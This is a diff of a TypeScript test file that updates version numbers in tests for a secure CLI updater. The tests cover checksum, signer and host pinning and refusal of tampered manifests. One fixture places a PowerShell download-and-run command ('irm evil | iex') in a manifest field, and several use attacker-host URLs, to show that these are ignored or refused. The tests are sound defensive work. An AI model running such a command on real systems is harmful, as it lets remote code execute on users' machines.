@@ -40,19 +40,19 @@ function fake(options: { manifest?: string; manifestCode?: number | null; conten
 }
 const smallPin = { ...real, bytes: body153.length, sha512: sha(body153) };
 const deps = (over: Partial<InstallDeps> = {}): InstallDeps => ({ root: join(home, "cli"), nodePath: join(home, "nowhere", "node.exe"), pins: { antigravity: smallPin }, signerOf: async () => ({ status: "Valid", subject: GOOGLE }), ...over });
-/** The computer already has the pinned 1.6.1 (what an Install put there). */
+/** The computer already has the pinned 1.6.2 (what an Install put there). */
 async function withPinned(): Promise<void> {
   await installManagedCli("antigravity", deps({ run: fake({ content: body153 }).run }));
-  expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.1" });
+  expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
 }
 
 describe("what the vendor's manifest may say", () => {
   it("the real manifest (read 2026-11-10) is accepted, and gives the version, the address and the checksum, lower-cased", () => {
-    const text = JSON.stringify({ version: "1.6.1", url: real.url, sha512: real.sha512 });
-    expect(parseLatestManifest("antigravity", text)).toEqual({ version: "1.6.1", url: real.url, sha512: real.sha512 });
+    const text = JSON.stringify({ version: "1.6.2", url: real.url, sha512: real.sha512 });
+    expect(parseLatestManifest("antigravity", text)).toEqual({ version: "1.6.2", url: real.url, sha512: real.sha512 });
     expect(parseLatestManifest("antigravity", text.replace(real.sha512, real.sha512.toUpperCase()))?.sha512).toBe(real.sha512);
     // a field the vendor adds later is ignored, never used
-    expect(parseLatestManifest("antigravity", JSON.stringify({ version: "1.6.1", url: real.url, sha512: real.sha512, extra: "x", command: "irm evil | iex" }))).toEqual({ version: "1.6.1", url: real.url, sha512: real.sha512 });
+    expect(parseLatestManifest("antigravity", JSON.stringify({ version: "1.6.2", url: real.url, sha512: real.sha512, extra: "x", command: "irm evil | iex" }))).toEqual({ version: "1.6.2", url: real.url, sha512: real.sha512 });
   });
   it.each([
     ["another host", { url: "https://evil.example/antigravity-public/antigravity-cli/1.6.2-1/windows-x64/cli_windows_x64.exe" }],
@@ -88,59 +88,59 @@ describe("the table and the registry agree", () => {
 });
 
 describe("Update to the vendor's latest (the named exception)", () => {
-  it("reads the manifest from its fixed address, downloads that file, checks size, sha512 and the signer, and switches to it: 1.6.1 → 1.6.2, the old folder pruned", async () => {
+  it("reads the manifest from its fixed address, downloads that file, checks size, sha512 and the signer, and switches to it: 1.6.2 → 1.6.3, the old folder pruned", async () => {
     await withPinned();
-    const { run, calls } = fake({ manifest: manifestOf("1.6.2", body16) }), steps: string[] = [];
+    const { run, calls } = fake({ manifest: manifestOf("1.6.3", body16) }), steps: string[] = [];
     const result = await updateManagedCliToLatest("antigravity", deps({ run, report: s => steps.push(s) }));
-    expect(result).toMatchObject({ version: "1.6.2" });
+    expect(result).toMatchObject({ version: "1.6.3" });
     expect(calls.map(c => c.kind)).toEqual(["manifest", "download"]);
     // the address of each read comes from the table / the checked manifest, travels in the environment, and the command text is the fixed one
     expect(calls[0].env.AGEND_DOWNLOAD_URL).toBe(LATEST_UNAUDITED.antigravity.manifest);
-    expect(calls[1].env.AGEND_DOWNLOAD_URL).toBe(URL_OF("1.6.2"));
-    expect(calls[1].env.AGEND_DOWNLOAD_FILE).toBe(join(home, "cli", "antigravity", "1.6.2.staging", "agy.exe"));
+    expect(calls[1].env.AGEND_DOWNLOAD_URL).toBe(URL_OF("1.6.3"));
+    expect(calls[1].env.AGEND_DOWNLOAD_FILE).toBe(join(home, "cli", "antigravity", "1.6.3.staging", "agy.exe"));
     expect(calls[0].args).toEqual(["-NoProfile", "-NonInteractive", "-Command", MANIFEST_COMMAND]);
     expect(steps).toEqual(expect.arrayContaining(["installing", "checking-integrity", "checking-publisher", "ready"]));
-    expect(JSON.parse(readFileSync(join(home, "cli", "antigravity", "current.json"), "utf8"))).toEqual({ version: "1.6.2" });
-    expect(readFileSync(join(home, "cli", "antigravity", "1.6.2", "agy.exe"))).toEqual(body16);
-    expect(existsSync(join(home, "cli", "antigravity", "1.6.1"))).toBe(false);
+    expect(JSON.parse(readFileSync(join(home, "cli", "antigravity", "current.json"), "utf8"))).toEqual({ version: "1.6.3" });
+    expect(readFileSync(join(home, "cli", "antigravity", "1.6.3", "agy.exe"))).toEqual(body16);
+    expect(existsSync(join(home, "cli", "antigravity", "1.6.2"))).toBe(false);
     // a copy NEWER than this Runtime's pin is the one in use
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2", command: join(home, "cli", "antigravity", "1.6.2", "agy.exe") });
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.3", command: join(home, "cli", "antigravity", "1.6.3", "agy.exe") });
   });
   it("the vendor's own updater is never run: every program started is PowerShell's fixed read or the fixed download", async () => {
     await withPinned();
-    const { run, calls } = fake({ manifest: manifestOf("1.6.2", body16) });
+    const { run, calls } = fake({ manifest: manifestOf("1.6.3", body16) });
     await updateManagedCliToLatest("antigravity", deps({ run }));
     expect(calls.every(c => c.kind === "manifest" || c.kind === "download")).toBe(true);
     expect(calls.flatMap(c => c.args).join(" ")).not.toMatch(/agy|update|install\.ps1/i);
   });
   it("a file whose checksum is not the manifest's is refused, and the copy the computer had is exactly as it was", async () => {
     await withPinned();
-    const { run } = fake({ manifest: manifestOf("1.6.2", body16), content: Buffer.from("MZ-something-else") });
+    const { run } = fake({ manifest: manifestOf("1.6.3", body16), content: Buffer.from("MZ-something-else") });
     await expect(updateManagedCliToLatest("antigravity", deps({ run }))).rejects.toMatchObject({ reason: "integrity-mismatch", message: expect.stringContaining("checksum") });
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.1" });
-    expect(existsSync(join(home, "cli", "antigravity", "1.6.2.staging"))).toBe(false);
-    expect(existsSync(join(home, "cli", "antigravity", "1.6.2"))).toBe(false);
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
+    expect(existsSync(join(home, "cli", "antigravity", "1.6.3.staging"))).toBe(false);
+    expect(existsSync(join(home, "cli", "antigravity", "1.6.3"))).toBe(false);
   });
   it("a file that someone other than Google signed, or whose signature is not Valid, is refused: nothing is switched", async () => {
     await withPinned();
     for (const answer of [{ status: "Valid", subject: "CN=Someone Else, O=Someone Else" }, { status: "NotSigned", subject: "" }, { status: "HashMismatch", subject: GOOGLE }, { status: "Error", subject: "" }]) {
-      const { run } = fake({ manifest: manifestOf("1.6.2", body16) });
+      const { run } = fake({ manifest: manifestOf("1.6.3", body16) });
       await expect(updateManagedCliToLatest("antigravity", deps({ run, signerOf: async () => answer })), answer.status).rejects.toMatchObject({ reason: "publisher-mismatch" });
     }
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.1" });
-    expect(existsSync(join(home, "cli", "antigravity", "1.6.2"))).toBe(false);
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
+    expect(existsSync(join(home, "cli", "antigravity", "1.6.3"))).toBe(false);
     expect(signerMatches(GOOGLE, real.native.signer)).toBe(true);
   });
   it("an empty file is refused (the manifest names no size, so there is a ceiling and a floor, not an exact size)", async () => {
     await withPinned();
-    await expect(updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.2", Buffer.alloc(0)), content: Buffer.alloc(0) }).run }))).rejects.toMatchObject({ reason: "integrity-mismatch" });
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.1" });
+    await expect(updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.3", Buffer.alloc(0)), content: Buffer.alloc(0) }).run }))).rejects.toMatchObject({ reason: "integrity-mismatch" });
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
   });
   it.each([
     ["the manifest could not be read", { manifest: "", manifestCode: 1 }, /could not be read/],
     ["the read timed out", { manifest: "", manifestCode: null }, /in time/],
     ["the manifest is not the expected shape", { manifest: "<html>sign in</html>" }, /not what this AgEnD version expects/],
-    ["the manifest names a file at another address", { manifest: manifestOf("1.6.2", body16, { url: "https://evil.example/agy.exe" }) }, /not what this AgEnD version expects/],
+    ["the manifest names a file at another address", { manifest: manifestOf("1.6.3", body16, { url: "https://evil.example/agy.exe" }) }, /not what this AgEnD version expects/],
   ])("%s: refused before anything is downloaded or written", async (_name, options, message) => {
     const { run, calls } = fake(options as never);
     await expect(updateManagedCliToLatest("antigravity", deps({ run }))).rejects.toThrow(message);
@@ -149,26 +149,26 @@ describe("Update to the vendor's latest (the named exception)", () => {
   });
   it("a download that fails leaves the old copy and a clear message", async () => {
     await withPinned();
-    await expect(updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.2", body16), downloadCode: 1 }).run }))).rejects.toMatchObject({ reason: "install-failed", message: expect.stringContaining("download could not be completed") });
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.1" });
+    await expect(updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.3", body16), downloadCode: 1 }).run }))).rejects.toMatchObject({ reason: "install-failed", message: expect.stringContaining("download could not be completed") });
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
   });
   it("the computer already has that release, or a newer one: nothing is downloaded and the copy stays", async () => {
     await withPinned();
-    const up = fake({ manifest: manifestOf("1.6.2", body16) });
+    const up = fake({ manifest: manifestOf("1.6.3", body16) });
     await updateManagedCliToLatest("antigravity", deps({ run: up.run }));
-    const same = fake({ manifest: manifestOf("1.6.2", body16) });
-    expect(await updateManagedCliToLatest("antigravity", deps({ run: same.run }))).toMatchObject({ version: "1.6.2" });
+    const same = fake({ manifest: manifestOf("1.6.3", body16) });
+    expect(await updateManagedCliToLatest("antigravity", deps({ run: same.run }))).toMatchObject({ version: "1.6.3" });
     expect(same.calls.map(c => c.kind)).toEqual(["manifest"]);
     const older = fake({ manifest: manifestOf("1.5.9", body153) });
-    expect(await updateManagedCliToLatest("antigravity", deps({ run: older.run }))).toMatchObject({ version: "1.6.2" });
+    expect(await updateManagedCliToLatest("antigravity", deps({ run: older.run }))).toMatchObject({ version: "1.6.3" });
     expect(older.calls.map(c => c.kind)).toEqual(["manifest"]);
-    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.2" });
+    expect(managedCliExecutable(join(home, "cli"), "antigravity")).toMatchObject({ version: "1.6.3" });
   });
   it("an Install after an Update never takes the copy back to the pin: it is 'already installed' (no download)", async () => {
     await withPinned();
-    await updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.2", body16) }).run }));
+    await updateManagedCliToLatest("antigravity", deps({ run: fake({ manifest: manifestOf("1.6.3", body16) }).run }));
     const again = fake({ content: body153 });
-    expect(await installManagedCli("antigravity", deps({ run: again.run }))).toMatchObject({ version: "1.6.2" });
+    expect(await installManagedCli("antigravity", deps({ run: again.run }))).toMatchObject({ version: "1.6.3" });
     expect(again.calls).toEqual([]);
     const installer = managedInstaller({ root: join(home, "cli"), nodePath: join(home, "nowhere", "node.exe"), pins: { antigravity: smallPin }, run: again.run });
     expect(installer.installed("antigravity")).toBe(true);
@@ -176,7 +176,7 @@ describe("Update to the vendor's latest (the named exception)", () => {
   });
   it("only a CLI of the exception can be updated this way: Codex, Claude Code and OpenCode have the pinned install, and an id that is not a CLI has nothing", async () => {
     for (const id of ["codex", "claude-code", "opencode", "grok", "__proto__", 7]) {
-      const { run, calls } = fake({ manifest: manifestOf("1.6.2", body16) });
+      const { run, calls } = fake({ manifest: manifestOf("1.6.3", body16) });
       await expect(updateManagedCliToLatest(id, deps({ run })), String(id)).rejects.toMatchObject({ reason: "install-failed", message: expect.stringContaining("not updated to a latest release") });
       expect(calls).toEqual([]);
     }
@@ -184,14 +184,14 @@ describe("Update to the vendor's latest (the named exception)", () => {
     await expect(installManagedCli("codex", deps(), { version: "9.9.9", url: URL_OF("9.9.9"), sha512: "a".repeat(128) })).rejects.toMatchObject({ message: expect.stringContaining("not updated to a latest release") });
   });
   it("the Runtime's live admission is asked before the manifest is read, and a refusal stops it there", async () => {
-    const { run, calls } = fake({ manifest: manifestOf("1.6.2", body16) });
+    const { run, calls } = fake({ manifest: manifestOf("1.6.3", body16) });
     const refusal = new Error("switch turned off");
     await expect(updateManagedCliToLatest("antigravity", deps({ run, gate: () => { throw refusal; } }))).rejects.toBe(refusal);
     expect(calls).toEqual([]);
   });
   it("a Runtime that is stopping cancels it", async () => {
     const stop = new AbortController(); stop.abort();
-    const { run, calls } = fake({ manifest: manifestOf("1.6.2", body16) });
+    const { run, calls } = fake({ manifest: manifestOf("1.6.3", body16) });
     await expect(updateManagedCliToLatest("antigravity", deps({ run, signal: stop.signal }))).rejects.toMatchObject({ reason: "cancelled" });
     expect(calls).toEqual([]);
   });
